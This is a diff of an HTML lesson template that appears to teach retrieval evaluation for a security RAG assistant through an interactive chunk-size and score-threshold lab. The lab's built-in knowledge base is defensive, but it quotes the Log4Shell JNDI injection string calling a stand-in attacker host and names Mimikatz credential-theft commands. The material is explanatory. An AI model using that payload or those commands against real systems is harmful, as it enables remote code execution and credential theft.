@@ -1,87 +1,108 @@
 {% extends "lesson_base.html" %}
 {% block content %}
-<div class="card">
-    <h3>From Chunks to a Vector Index</h3>
-    <p>After chunking, you encode each chunk into a vector using a sentence embedding model. All chunk vectors together form a <strong>vector index</strong> -- an embedding matrix you search against at query time:</p>
-    <table class="info-table">
-        <thead><tr><th>Step</th><th>Input</th><th>Output</th><th>When</th></tr></thead>
-        <tbody>
-            <tr><td>1. Chunk</td><td>Raw documents</td><td>List of N text chunks</td><td>Once (offline)</td></tr>
-            <tr><td>2. Encode</td><td>N text chunks</td><td>Embedding matrix (N x 384)</td><td>Once (offline)</td></tr>
-            <tr><td>3. Query</td><td>User question</td><td>Query vector (1 x 384)</td><td>Every search</td></tr>
-            <tr><td>4. Rank</td><td>Query vector vs embedding matrix</td><td>Cosine similarity scores (N,)</td><td>Every search</td></tr>
-            <tr><td>5. Return</td><td>Top-k scores</td><td>k most relevant chunks</td><td>Every search</td></tr>
-        </tbody>
-    </table>
-    <p>Steps 1-2 are done once. Steps 3-5 run in milliseconds because the expensive encoding is already done.</p>
+<style>
+    .rt-bench { display: grid; grid-template-columns: minmax(0, 1fr) minmax(0, 1fr); gap: 14px 18px; align-items: stretch; }
+    .rt-bench > .lk-stats { grid-template-columns: repeat(3, minmax(0, 1fr)); }
+    .rt-box { display: grid; align-content: start; gap: 4px; min-width: 0; padding: 18px 14px 14px; border: 1px solid var(--border); border-radius: 18px; background: var(--panel); }
+    .rt-box > .lk-label { padding: 0 8px 8px; }
+    .rt-q { display: grid; grid-template-columns: minmax(0, 1fr) auto; gap: 12px; align-items: center; min-height: 44px; padding: 6px 8px; border: 1px solid transparent; border-radius: 10px; background: none; color: var(--text); font: 500 14.5px/1.35 var(--font-ui); text-align: left; cursor: pointer; }
+    .rt-q:hover { background: var(--card-hover); }
+    .rt-q[aria-pressed="true"] { border-color: color-mix(in srgb, var(--stage-accent) 50%, transparent); background: color-mix(in srgb, var(--stage-accent) 14%, transparent); }
+    .rt-hits { gap: 14px; }
+    .rt-hit { display: grid; grid-template-columns: 22px minmax(0, 1fr) 50px; gap: 4px 10px; align-items: baseline; padding: 0 8px; font-size: 14.5px; line-height: 1.45; color: var(--text-dim); }
+    .rt-hit b { color: var(--text); font-weight: 600; }
+    .rt-hit > output { text-align: right; font-weight: 600; color: var(--text); font-variant-numeric: tabular-nums; }
+    .rt-hit > i { position: relative; grid-column: 2 / -1; height: 7px; border-radius: 3px; background: color-mix(in srgb, var(--text) 8%, transparent); }
+    .rt-hit > i::before { content: ''; position: absolute; inset: 0 auto 0 0; width: var(--v); border-radius: 3px; background: var(--neutral); }
+    .rt-hit.right > i::before { background: var(--good); }
+    .rt-hit > i::after { content: ''; position: absolute; left: var(--w); top: -4px; width: 2px; height: 15px; background: var(--stage-accent); }
+    .rt-hit > p { grid-column: 2 / -1; margin: 0; font-size: 13.5px; }
+    .rt-hit.off { opacity: 0.62; }
+    @media (max-width: 1000px) { .rt-bench { grid-template-columns: minmax(0, 1fr); } }
+</style>
+
+<div class="card lk">
+    <h3>Test the search before a model speaks for it</h3>
+    <p>Eight questions have an answer in the six documents of the lab. The ninth has none and should return nothing. <b>Your task:</b> pass all nine with the right chunk size and minimum score.</p>
+    <div class="lk-controls">
+        <div class="lk-seg" id="size" role="group" aria-label="Words per chunk and overlap"><button type="button" data-c="60" aria-pressed="true">Chunks of 60 words</button><button type="button" data-c="30" aria-pressed="false">30 words</button><button type="button" data-c="20" aria-pressed="false">20 words</button></div>
+        <label class="lk-ctl"><span>Minimum score for a hit</span><output id="minOut"></output><input id="min" type="range" min="0" max="0.6" step="0.02" value="0"></label>
+    </div>
+    <div class="rt-bench">
+        <div class="lk-stats" aria-live="polite">
+            <div class="lk-stat" id="tPass"><span class="lk-label">Passed</span><b id="pass"></b></div>
+            <div class="lk-stat"><span class="lk-label">MRR</span><b id="mrr"></b></div>
+            <div class="lk-stat"><span class="lk-label">Chunks</span><b id="num"></b></div>
+        </div>
+        <div class="lk-result" id="say" style="--room:112px" role="status"></div>
+        <div class="rt-box" id="qs"><span class="lk-label">Choose a question</span></div>
+        <div class="rt-box rt-hits" id="hits" aria-live="polite"></div>
+    </div>
+    <p class="lk-src">Similarities measured with all-MiniLM-L6-v2. Overlap: 15, 10 and 5 words. MRR counts the eight questions with an answer. The upright line is your minimum score.</p>
 </div>
 
-<div class="card">
-    <h3>Building the Vector Index</h3>
-    <pre><code class="language-python">from sentence_transformers import SentenceTransformer
-from sklearn.metrics.pairwise import cosine_similarity
-import numpy as np
-
-model = SentenceTransformer("all-MiniLM-L6-v2")
-
-# Assume chunks is a list of strings from step 1
-chunks = [
-    "Mimikatz can extract plaintext passwords from LSASS process memory...",
-    "To detect LSASS dumping, monitor for process access events (Sysmon ID 10)...",
-    "SSH brute force attacks generate many failed authentication events...",
-    "DNS tunnelling encodes exfiltrated data in DNS query subdomains...",
-    "Ransomware typically encrypts files using AES-256 and stores the key...",
-]
-
-# Encode all chunks (done once, offline)
-chunk_embeddings = model.encode(chunks)
-print(f"Index shape: {chunk_embeddings.shape}")  # (5, 384)</code></pre>
-</div>
-
-<div class="card">
-    <h3>Retrieving Relevant Chunks</h3>
-    <pre><code class="language-python">def retrieve(query, chunk_embeddings, chunks, k=3):
-    """Retrieve the top-k most relevant chunks for a query."""
-    query_vec = model.encode([query])
-    scores = cosine_similarity(query_vec, chunk_embeddings)[0]
-    top_k_indices = np.argsort(scores)[::-1][:k]
-
-    results = []
-    for idx in top_k_indices:
-        results.append({
-            "chunk": chunks[idx],
-            "score": float(scores[idx]),
-            "index": int(idx),
-        })
-    return results
-
-# Test it
-results = retrieve("how to detect credential dumping", chunk_embeddings, chunks)
-for r in results:
-    print(f"[{r['score']:.3f}] {r['chunk'][:80]}...")</code></pre>
-</div>
-
-<div class="card">
-    <h3>Evaluating Retrieval Quality</h3>
-    <p>Before connecting retrieval to an LLM, verify that the right chunks come back for your expected queries. The scores can be low: compare them inside one query, and look at the rank:</p>
-    <table class="info-table">
-        <thead><tr><th>Test query</th><th>Expected top chunk</th><th>Pass?</th></tr></thead>
-        <tbody>
-            <tr><td>"how to detect credential dumping"</td><td>LSASS dumping detection (Sysmon ID 10)</td><td>Check top-1</td></tr>
-            <tr><td>"what is DNS tunnelling"</td><td>DNS tunnelling encodes data in subdomains</td><td>Check top-1</td></tr>
-            <tr><td>"ransomware encryption method"</td><td>Ransomware typically encrypts with AES-256</td><td>Check top-1</td></tr>
-        </tbody>
-    </table>
-    <p>If the correct chunk does not appear in the top-3 results, the problem is in your chunking strategy or embedding model -- not in the LLM. Fix retrieval <em>before</em> adding generation.</p>
+<div class="card lk">
+    <h3>What is new against semantic search</h3>
+    <figure class="lk-code"><figcaption>Each vector keeps its source and its text, because the model will read the text</figcaption><pre class="language-python"><code class="language-python">all_chunks.append((doc_id, chunk))            # name and text, side by side
+index = model.encode([c for _, c in all_chunks])</code></pre></figure>
 </div>
 {% endblock %}
 
 {% block security %}
-<div class="security-callout">
-    <strong>Cybersecurity tie-in:</strong> Retrieval is the most critical component of a RAG security assistant.
-    If the wrong chunk is retrieved, the LLM may generate a confident answer from irrelevant context --
-    potentially giving incorrect remediation advice during an active incident. Always evaluate retrieval quality
-    independently before trusting the full pipeline. A wrong answer from a trusted tool is more dangerous than
-    no answer at all.
-</div>
+<div class="lk-note lk-sec"><i></i><b>Security angle</b><p>A wrong page produces a confident, wrong instruction during an incident. Ask a vendor how often the right document is found, not only how good the answers sound.</p></div>
+{% endblock %}
+
+{% block scripts %}
+<script>
+(function () {
+    const $ = id => document.getElementById(id);
+    // The six documents of the lab, cut in the browser. SIM holds the measured similarity x 1000 of each question to each chunk.
+    const KB = {
+        mimikatz: "Mimikatz extracts plaintext passwords and NTLM hashes from Windows LSASS memory. Common techniques: sekurlsa::logonpasswords, lsadump::dcsync, kerberos::golden for Golden Ticket attacks. Detection: monitor LSASS memory access by non-system processes using Sysmon Event ID 10. Unexpected lsass.exe access from procdump, taskmgr, or unsigned binaries triggers high alerts. Mitigations: Credential Guard, disable WDigest, Protected Users group, LSA Protection. Audit directory service access (Event ID 4662); baseline normal replication to spot dcsync.",
+        log4shell: "CVE-2021-44228 Log4Shell is a critical RCE vulnerability in Apache Log4j2 versions 2.0-beta9 through 2.14.1. Attack vector: inject ${jndi:ldap://attacker.com/x} into any logged HTTP field. Exploitable via User-Agent, X-Forwarded-For, or any parameter that gets logged. No authentication required; CVSS score 10.0. Remediation: upgrade to Log4j 2.17.1 or later. If you cannot upgrade yet: remove the JndiLookup class from the log4j-core jar. Detection: outbound LDAP from application servers; jndi patterns in web access logs.",
+        ransomware: "Ransomware incident response: Phase 1 (0-30 min) confirm indicators and identify Patient Zero. Do NOT reboot infected machines — memory forensics may be needed. Phase 2 (30 min to 2 hr): isolate via VLAN not shutdown, disable compromised accounts, block C2 at perimeter. Phase 3 (2-24 hr): remove persistence mechanisms, reset all credentials, patch initial access vector. Phase 4 (1-7 days): restore from clean backups, prioritise critical systems, monitor for re-infection. Phase 5: root cause analysis, update detection rules, test backup integrity.",
+        lateral_movement: "Lateral movement allows attackers to progressively move through a network after initial compromise. Detect via SMB authentication anomalies (Event ID 4624 type 3), unusual RDP connections. PsExec and WMI remote execution are common lateral movement tools; monitor process creation. Pass-the-Hash attacks reuse NTLM hashes without knowing plaintext passwords. Baseline normal admin behaviour to distinguish legitimate from malicious activity. Alert on admin tools appearing on non-admin workstations.",
+        phishing: "Phishing emails impersonate trusted entities to steal credentials or deliver malware. Identify phishing by checking SPF, DKIM, and DMARC alignment in email headers. Inspect sender domain age and URL redirect chains for suspicious redirects. Hash attachments and check against VirusTotal; sandbox unknown executables. Spear-phishing targets specific individuals using OSINT from LinkedIn and social media. Business Email Compromise (BEC) uses lookalike domains and urgency to bypass scrutiny.",
+        network_segmentation: "Network segmentation limits lateral movement by dividing infrastructure into isolated zones. DMZ hosts internet-facing services; separate VLAN for OT and ICS systems; isolated network for domain controllers. Zero-trust architecture verifies every request and assumes breach at all times. Microsegmentation uses host-based or gateway firewalls to restrict east-west traffic. VLAN-based segmentation is fast to implement; SDN-based microsegmentation scales better. Document all segment boundaries and authorised communication paths in a network diagram." };
+    const Q = [['How to detect LSASS memory access by attackers?', 'mimikatz'], ['What steps to take when ransomware is detected?', 'ransomware'], ['How to limit attacker movement between network zones?', 'network_segmentation'], ['What does zero trust mean?', 'network_segmentation'], ['Which event ID shows a network logon?', 'lateral_movement'], ['How do I check whether an email is genuine?', 'phishing'], ['Should I reboot an infected machine?', 'ransomware'], ['How do I spot dcsync?', 'mimikatz'], ['What is the best antivirus software to buy?', null]];
+    const OVER = { 60: 15, 30: 10, 20: 5 };
+    const SIM = {
+        60: [[645,280,145,173,79,65,316,306,244,216,168,100], [220,168,46,31,716,318,186,304,269,116,-47,-95], [134,205,127,105,70,84,368,116,209,222,443,413], [86,174,77,2,69,158,164,237,210,200,158,-38], [190,215,182,250,75,109,342,216,122,206,177,131], [82,8,-10,34,34,46,89,150,423,314,13,-37], [161,133,120,117,483,468,204,249,125,67,23,-46], [201,543,65,53,153,101,220,167,130,133,74,24], [217,126,23,15,255,209,177,189,187,181,170,119]],
+        30: [[665,682,302,164,85,160,249,81,313,144,88,268,260,356,165,220,257,153,230,92,156], [186,198,210,-10,10,21,-23,699,393,201,329,155,183,250,246,331,204,-37,8,-67,-74], [144,145,200,102,95,160,167,-26,274,131,65,393,128,229,66,150,285,456,314,434,400], [80,90,170,72,155,-8,-41,113,100,153,134,178,120,204,171,154,223,278,340,-16,151], [172,233,191,121,244,275,204,90,231,157,90,396,329,273,94,193,197,155,216,154,204], [115,45,62,-53,19,23,8,108,109,-31,79,82,64,74,435,446,253,-19,53,-64,-70], [130,235,213,94,89,68,-14,473,286,252,451,198,166,315,128,190,145,-9,73,-30,-9], [216,212,414,42,100,67,28,138,240,208,131,201,224,192,80,196,167,118,130,-25,16], [182,234,257,3,29,-6,10,218,165,190,263,146,117,159,67,172,196,129,194,169,6]],
+        20: [[533,687,474,268,183,197,49,180,249,106,343,181,79,85,295,186,381,318,196,124,248,169,69,216,204,100,156], [169,125,166,133,12,13,47,28,-23,713,452,216,255,345,130,101,170,323,225,155,375,126,-28,22,14,-92,-74], [121,156,83,209,111,214,25,100,167,-22,154,336,45,66,526,159,215,111,97,104,267,225,440,255,336,393,400], [79,127,55,180,70,31,175,13,-41,171,-2,110,180,107,201,125,116,207,197,117,177,183,-6,449,61,-49,151], [143,316,294,225,110,138,284,230,204,100,148,164,175,107,452,430,182,198,111,89,185,225,125,183,153,126,204], [120,45,-5,2,-46,18,33,40,8,121,58,-86,30,75,131,85,58,176,458,449,220,323,-86,49,36,-16,-70], [74,212,216,132,111,59,98,118,-14,497,676,203,317,507,183,154,117,247,115,56,278,63,-26,50,62,-48,-9], [202,221,134,212,51,27,132,103,28,157,166,190,137,140,180,169,185,155,109,83,185,104,51,141,45,24,16], [172,196,201,140,29,44,42,19,10,260,254,189,134,266,150,50,141,206,126,91,275,154,74,175,135,100,6]] };
+    const CHUNKS = {};
+    Object.keys(OVER).forEach(c => {
+        CHUNKS[c] = [];
+        Object.entries(KB).forEach(([id, t]) => { const w = t.split(' '); for (let i = 0; i < w.length; i += c - OVER[c]) { const p = w.slice(i, i + +c); if (p.length >= 10) CHUNKS[c].push([id, p.join(' ')]); } });
+    });
+    let size = '60', now = 3;
+
+    // best chunks of a question; rank is the place of the first right document in the top 5 above the minimum
+    function look(n) {
+        const s = SIM[size][n], min = +$('min').value * 1000, top = s.map((v, i) => i).sort((a, b) => s[b] - s[a]).slice(0, 5);
+        const at = top.findIndex(i => CHUNKS[size][i][0] === Q[n][1]), rank = at >= 0 && s[top[at]] >= min ? at + 1 : 0, first = s[top[0]] >= min;
+        return { top, s, min, rank, ok: Q[n][1] ? rank === 1 : !first, chip: Q[n][1] ? (rank ? 'rank ' + rank : at < 0 ? 'not in top 5' : 'below minimum') : first ? 'returns a page' : 'returns nothing' };
+    }
+    function draw() {
+        const all = Q.map((_, n) => look(n)), passed = all.filter(r => r.ok).length, r = all[now];
+        $('minOut').textContent = (+$('min').value).toFixed(2);
+        $('pass').innerHTML = passed + '<small>of 9</small>'; $('tPass').className = 'lk-stat' + (passed === 9 ? ' is-good' : '');
+        $('mrr').textContent = (all.slice(0, 8).reduce((a, x) => a + (x.rank ? 1 / x.rank : 0), 0) / 8).toFixed(2);
+        $('num').textContent = CHUNKS[size].length;
+        $('qs').querySelectorAll('button').forEach((b, n) => { b.setAttribute('aria-pressed', n === now); b.lastChild.className = 'lk-chip ' + (all[n].ok ? 'is-good' : 'is-bad'); b.lastChild.textContent = all[n].chip; });
+        const say = passed === 9 ? ['is-good', 'All nine passed', 'Chunks of 30 words, and a minimum that fits them. For other documents or another model you would have to measure again.']
+            : all.slice(0, 8).some(x => x.chip === 'below minimum') ? ['is-bad', 'The minimum refuses a right document', 'Good hits often score below 0.40 here. Lower the minimum.']
+            : size === '60' ? ['is-warn', 'Zero trust drowns in a chunk of 60 words', 'It is one sentence among others. Give it a smaller chunk.']
+            : size === '20' ? ['is-warn', 'Now another question gets worse', 'With 20 words, network zones falls to rank 2. Smaller is not always better.']
+            : ['is-warn', 'Eight are right, the ninth still returns a page', 'Raise the minimum until the question about antivirus finds nothing.'];
+        $('say').className = 'lk-result ' + say[0]; $('say').innerHTML = `<div><b>${say[1]}</b><p>${say[2]}</p></div>`;
+        const short = t => { const w = t.split(' '); return w.slice(0, 9).join(' ') + ' ...'; };
+        $('hits').innerHTML = '<span class="lk-label">Its five best chunks</span>' + r.top.map((i, n) => { const c = CHUNKS[size][i], esc = short(c[1]).replace(/</g, '&lt;'); return `<div class="rt-hit${c[0] === Q[now][1] ? ' right' : ''}${r.s[i] < r.min ? ' off' : ''}" style="--v:${r.s[i] / 8}%;--w:${r.min / 8}%"><span>${n + 1}</span><b>${c[0].replace('_', ' ')}</b><output>${(r.s[i] / 1000).toFixed(2)}</output><i></i><p>${esc}</p></div>`; }).join('');
+    }
+    Q.forEach((q, n) => { const b = document.createElement('button'); b.type = 'button'; b.className = 'rt-q'; b.append(q[0], document.createElement('span')); b.addEventListener('click', () => { now = n; draw(); }); $('qs').append(b); });
+    $('size').addEventListener('click', e => { const b = e.target.closest('button'); if (!b) return; $('size').querySelectorAll('button').forEach(o => o.setAttribute('aria-pressed', o === b)); size = b.dataset.c; draw(); });
+    $('min').addEventListener('input', draw);
+    draw();
+})();
+</script>
 {% endblock %}
